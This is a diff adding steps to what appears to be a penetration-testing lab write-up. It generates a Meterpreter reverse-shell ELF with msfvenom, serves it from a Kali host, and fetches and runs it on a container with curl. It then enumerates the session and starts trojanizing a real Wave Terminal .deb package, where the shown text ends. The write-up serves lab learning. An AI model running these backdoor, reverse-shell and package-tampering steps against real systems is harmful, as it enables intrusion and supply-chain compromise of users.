@@ -41,9 +41,68 @@ Expected output:<br>
 You should now be able to ssh to your machine
 
 # Backdoor an Application
+Generate payload on Kali and start staging:
+```
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=4444 -f elf -o backdoor
+python3 -m http.server 8000
+```
 
+Set a handler in a second terminal:
+```
+msfconsole -q 
+use exploit/multi/handler
+set payload linux/x64/meterpreter/reverse_tcp
+set LHOST 192.168.77.60
+set LPORT 4444
+run -j
+```
+
+On your container, download the backdoor:
+```
+curl http://192.168.77.60:8000/backdoor -o /tmp/backdoor
+chmod +x /tmp/backdoor
+/tmp/backdoor &
+```
+
+Back on Kali, open the session:
+```
+sessions -i 1
+sysinfo
+```
+
+Session starting and sysinfo (hostname equivalent) output:<br>
+<img width="867" height="220" alt="image" src="https://github.com/user-attachments/assets/b1e4c9a8-2b83-44fc-8ace-f9e59ae82a1c" />
+
+
+Enum table:
+
+| Command | Worked? | Notes |
+| -- | -- | -- |
+`sysinfo` | Y | hostname (ws-02), OS (Ubuntu 22.04), arch (x64)
+`getuid` | Y | Gives the current user (bthomas)
+`ps` | Y | Currently running processes (apache, sshd, postgres, etc.)
+`hashdump` | N | `hashdump` requires priv extension which is not supported on this meterpreter type.
+`run post/multi/recon/local_exploit_suggester` | Y | Scans target system for local privilege escalation methods available to the user. `/persistence/init_systemd`, `/persistence/motd`, `/local/pkexec`, `/local/su_login`, and `/persistence/bash_profile` are available.
+`shell` | Y | Drops into a bash shell
+ 
 # Backdoor a .deb package
+On your container, download Wave Terminal:
+```
+wget https://github.com/wavetermdev/waveterm/releases/download/v0.14.5/waveterm-linux-amd64-0.14.5.deb
+```
 
+Unpack:
+```
+dpkg-deb -R waveterm-linux-amd64-0.14.5.deb waveterm-linux-amd64-0.14.5
+cd waveterm-linux-amd64-0.14.5/DEBIAN/
+ls
+```
+Confirmation:<br>
+<img width="751" height="122" alt="image" src="https://github.com/user-attachments/assets/a90c89fd-eb86-4b6a-bcf6-4ebf56c6c554" /><br>
+On Kali, base64-encode your backdoor and serve it:
+```
+base64 ~/Desktop/backdoor > ~/Desktop/y.b
+```
 # Stolen Credentials: ssh_login
 
 # Verify, Document, Clean Up
